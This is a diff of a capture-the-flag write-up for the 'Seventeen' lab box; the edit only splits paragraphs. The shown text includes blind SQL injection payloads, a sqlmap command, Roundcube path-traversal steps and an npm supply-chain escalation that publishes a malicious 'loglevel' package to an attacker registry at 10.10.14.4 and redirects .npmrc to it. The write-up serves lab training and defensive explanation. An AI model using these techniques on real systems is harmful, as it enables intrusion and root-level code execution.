@@ -40,7 +40,9 @@ PORT     STATE SERVICE VERSION
 8000/tcp open  http    Apache httpd 2.4.38 (Debian)
 ```
 
-Two Apache versions on one host, one Ubuntu and one Debian, is a tell on its own. Different operating systems behind the same IP usually means containers, and that detail pays out later. The front page calls itself seventeen.htb, so the first job is to ask the server what other names it answers to. Web servers can host many sites on one address and decide which to serve by the `Host:` header your browser sends, the way one phone number can ring several different desks if you say the right name to the operator. Fuzz that header with `wfuzz` and filter out the boilerplate, and the operator hands you a directory.
+Two Apache versions on one host, one Ubuntu and one Debian, is a tell on its own. Different operating systems behind the same IP usually means containers, and that detail pays out later. The front page calls itself seventeen.htb, so the first job is to ask the server what other names it answers to.
+
+Web servers can host many sites on one address and decide which to serve by the `Host:` header your browser sends, the way one phone number can ring several different desks if you say the right name to the operator. Fuzz that header with `wfuzz` and filter out the boilerplate, and the operator hands you a directory.
 
 ```
 $ wfuzz -u http://10.10.10.x -H "Host: FUZZ.seventeen.htb" --hw 18 ...
@@ -60,7 +62,9 @@ The exam site has a page that loads a quiz by number, `?p=take_exam&id=1`. Any t
 ?p=take_exam&id=1' AND 4755=4756 AND 'a'='a   → "Unknown Exam ID" (false)
 ```
 
-This is boolean-based blind injection (the bug class is logged as CVE-2020-12725 for this exam software). The database never prints its answers to you. It just behaves one way for true and another way for false, so you interrogate it one yes-or-no question at a time. Think of it like a hostage on the phone who can only tap once for yes and twice for no. You cannot ask "what is the password," but you can ask "is the first letter past M," then "past S," and narrow it down, letter by letter, until you have spelled the whole thing out of taps. Slow, mechanical, and total. Hand the pattern to `sqlmap` and let it do the tapping.
+This is boolean-based blind injection (the bug class is logged as CVE-2020-12725 for this exam software). The database never prints its answers to you. It just behaves one way for true and another way for false, so you interrogate it one yes-or-no question at a time. Think of it like a hostage on the phone who can only tap once for yes and twice for no.
+
+You cannot ask "what is the password," but you can ask "is the first letter past M," then "past S," and narrow it down, letter by letter, until you have spelled the whole thing out of taps. Slow, mechanical, and total. Hand the pattern to `sqlmap` and let it do the tapping.
 
 ```
 $ sqlmap -u 'http://exam.seventeen.htb/?p=take_exam&id=1' \
@@ -94,7 +98,9 @@ I am writing it in brackets on purpose. The real version is shorter than this se
 
 That building is mastermailer, a Roundcube 1.4.2 webmail server, and its installer is still live. A finished install removes the setup directory. This one left it standing, which is the whole opening, because the installer runs as the web app and trusts its own forms completely.
 
-Roundcube's installer carries CVE-2020-12640. When it writes out a config, it lets you name a plugin, and it builds a file path out of that name without checking it for `../` climbing. Picture a hotel checkout form that asks which room safe to empty and then walks to exactly that room. Write your own home address in the room field and the clerk dutifully walks off the property to your house and empties your safe instead. The form was built to read a number on the desk. It will just as happily read an address that leads off the grounds.
+Roundcube's installer carries CVE-2020-12640. When it writes out a config, it lets you name a plugin, and it builds a file path out of that name without checking it for `../` climbing. Picture a hotel checkout form that asks which room safe to empty and then walks to exactly that room.
+
+Write your own home address in the room field and the clerk dutifully walks off the property to your house and empties your safe instead. The form was built to read a number on the desk. It will just as happily read an address that leads off the grounds.
 
 So you intercept the "create config" POST and steer that plugin field across the disk to the locker from the last section.
 
@@ -164,7 +170,9 @@ $ npm publish --registry http://10.10.14.4:4873   # malicious loglevel@2.0.1
 $ echo 'registry=http://10.10.14.4:4873/' > ~/.npmrc
 ```
 
-Then you publish your own `loglevel`, version 2.0.1, higher than the real 1.8.0 so npm prefers it, with a postinstall step that runs your code. Think of it like a contractor who builds from a parts catalog, and you slipped him a catalog with your phone number printed over the real supplier's. He calls the number on the page he was handed. He has no way to know it rings your desk instead of the warehouse. When root runs the startup script, npm fetches your `loglevel` from your registry and runs your install hook as root.
+Then you publish your own `loglevel`, version 2.0.1, higher than the real 1.8.0 so npm prefers it, with a postinstall step that runs your code. Think of it like a contractor who builds from a parts catalog, and you slipped him a catalog with your phone number printed over the real supplier's. He calls the number on the page he was handed.
+
+He has no way to know it rings your desk instead of the warehouse. When root runs the startup script, npm fetches your `loglevel` from your registry and runs your install hook as root.
 
 ```
 kavi@seventeen:~$ sudo /opt/app/startup.sh
@@ -179,9 +187,13 @@ The script did exactly its job. It installed a dependency. The only thing that c
 
 ## 0x07 · the honest caveat
 
-Every step on Seventeen is a building trusting an address it never checked. The exam form trusted that a number in the URL was only ever a number, and it became a query. The installer trusted that a plugin name was only ever a name, and it became a file path that climbed off the disk. Those two are the same disease that powers SQL injection and path traversal everywhere. Somewhere a program took a stranger's text and let part of it reach into the machinery and pull a lever, instead of holding it as inert data. That line between data and instruction is the entire job, and this box crosses it twice in the first three rooms.
+Every step on Seventeen is a building trusting an address it never checked. The exam form trusted that a number in the URL was only ever a number, and it became a query. The installer trusted that a plugin name was only ever a name, and it became a file path that climbed off the disk.
 
-But the step that should keep you up is the last one, because nothing there was a bug. npm did precisely what it is built to do. It read a config file and downloaded from the registry that file named. The vulnerability was a chain of small, reasonable-looking trusts. A password reused across a database and a login. A sudo rule that preserved a home directory. A writable config that decides where your code comes from. None of those is exploitable alone, and stacked together they install an attacker's code as root with no exploit anywhere in sight. This is what a supply-chain compromise actually looks like up close. You do not break the build. You change where the build shops, and you let it import you. The patch for an injection bug is a date on a calendar. The patch for "we trusted the registry pointer" is paranoia about every input that decides where your software comes from, and that one does not arrive on a Tuesday.
+Those two are the same disease that powers SQL injection and path traversal everywhere. Somewhere a program took a stranger's text and let part of it reach into the machinery and pull a lever, instead of holding it as inert data. That line between data and instruction is the entire job, and this box crosses it twice in the first three rooms.
+
+But the step that should keep you up is the last one, because nothing there was a bug. npm did precisely what it is built to do. It read a config file and downloaded from the registry that file named. The vulnerability was a chain of small, reasonable-looking trusts. A password reused across a database and a login. A sudo rule that preserved a home directory. A writable config that decides where your code comes from.
+
+None of those is exploitable alone, and stacked together they install an attacker's code as root with no exploit anywhere in sight. This is what a supply-chain compromise actually looks like up close. You do not break the build. You change where the build shops, and you let it import you. The patch for an injection bug is a date on a calendar. The patch for "we trusted the registry pointer" is paranoia about every input that decides where your software comes from, and that one does not arrive on a Tuesday.
 
 ## 0x08 · outro
 
